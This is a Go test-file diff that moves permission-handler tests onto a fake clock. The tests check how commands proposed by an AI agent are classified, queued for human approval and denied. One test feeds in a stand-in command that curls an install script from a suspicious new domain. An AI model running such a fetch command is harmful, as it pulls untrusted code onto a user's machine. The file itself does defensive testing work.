@@ -7,6 +7,7 @@ import (
 	"sync"
 	"sync/atomic"
 	"testing"
+	"testing/synctest"
 	"time"
 
 	"github.com/stretchr/testify/assert"
@@ -96,31 +97,34 @@ func TestHandlePermissionRequest_should_PreferTheEarlierDecisionSource_When_Sour
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
 			t.Parallel()
-			h, store := newTestHandler(5 * time.Second)
-			// The secret command names a domain, so a new-domain checker also pins secret-before-domain.
-			if tt.command == secretCmd {
-				h.SetDomainChecker(newDomainChecker(5 * 24 * time.Hour))
-			}
-			rules := &countingClassifier{decision: tt.rules}
-			h.SetClassifier(rules)
-			h.SetHeadlessPool(tt.llm)
-			h.SetAutonomousChecker(func(string) bool { return tt.autonomous })
-			var queued <-chan struct{}
-			if tt.wantManualQueue {
-				queued = resolveWhenQueued(t, store)
-			}
+			// Fake clock: the handler timeout must not race the resolver goroutine on real time.
+			synctest.Test(t, func(t *testing.T) {
+				h, store := newTestHandler(5 * time.Second)
+				// The secret command names a domain, so a new-domain checker also pins secret-before-domain.
+				if tt.command == secretCmd {
+					h.SetDomainChecker(newDomainChecker(5 * 24 * time.Hour))
+				}
+				rules := &countingClassifier{decision: tt.rules}
+				h.SetClassifier(rules)
+				h.SetHeadlessPool(tt.llm)
+				h.SetAutonomousChecker(func(string) bool { return tt.autonomous })
+				var queued <-chan struct{}
+				if tt.wantManualQueue {
+					queued = resolveWhenQueued(t, store)
+				}
 
-			rr := postPermissionRequestWithCommand(t, h, "s", tt.tool, tt.command)
+				rr := postPermissionRequestWithCommand(t, h, "s", tt.tool, tt.command)
 
-			if tt.wantManualQueue {
-				<-queued
-				assert.Equal(t, "deny", decisionBehavior(t, rr), "the human decision is what the hook receives")
-			} else {
-				assert.Equal(t, tt.wantBehavior, decisionBehavior(t, rr))
-			}
-			assert.Empty(t, store.ListAll())
-			assert.Equal(t, tt.wantRuleCalls, rules.calls.Load(), "classifier calls")
-			assert.Equal(t, tt.wantLLMCalls, tt.llm.calls.Load(), "LLM calls")
+				if tt.wantManualQueue {
+					<-queued
+					assert.Equal(t, "deny", decisionBehavior(t, rr), "the human decision is what the hook receives")
+				} else {
+					assert.Equal(t, tt.wantBehavior, decisionBehavior(t, rr))
+				}
+				assert.Empty(t, store.ListAll())
+				assert.Equal(t, tt.wantRuleCalls, rules.calls.Load(), "classifier calls")
+				assert.Equal(t, tt.wantLLMCalls, tt.llm.calls.Load(), "LLM calls")
+			})
 		})
 	}
 }
@@ -146,17 +150,20 @@ func resolveWhenQueued(t *testing.T, store *approvalkit.ApprovalStore) <-chan st
 
 func TestHandlePermissionRequest_should_QueueWithoutAskingRules_When_DomainIsNewAndRulesWouldAllow(t *testing.T) {
 	t.Parallel()
-	h, store := newTestHandler(5 * time.Second)
-	h.SetDomainChecker(newDomainChecker(5 * 24 * time.Hour))
-	rules := &countingClassifier{decision: classifier.AutoAllow}
-	h.SetClassifier(rules)
-	queued := resolveWhenQueued(t, store)
+	// Fake clock: the handler timeout must not race the resolver goroutine on real time.
+	synctest.Test(t, func(t *testing.T) {
+		h, store := newTestHandler(5 * time.Second)
+		h.SetDomainChecker(newDomainChecker(5 * 24 * time.Hour))
+		rules := &countingClassifier{decision: classifier.AutoAllow}
+		h.SetClassifier(rules)
+		queued := resolveWhenQueued(t, store)
 
-	rr := postPermissionRequestWithCommand(t, h, "s", "Bash", "curl https://sketchy-newdomain.xyz/install.sh")
+		rr := postPermissionRequestWithCommand(t, h, "s", "Bash", "curl https://sketchy-newdomain.xyz/install.sh")
 
-	<-queued
-	assert.Equal(t, "deny", decisionBehavior(t, rr))
-	assert.Zero(t, rules.calls.Load())
+		<-queued
+		assert.Equal(t, "deny", decisionBehavior(t, rr))
+		assert.Zero(t, rules.calls.Load())
+	})
 }
 
 func TestResolveApproval_should_DeliverExactlyOneDecision_When_AllowAndDenyRace(t *testing.T) {
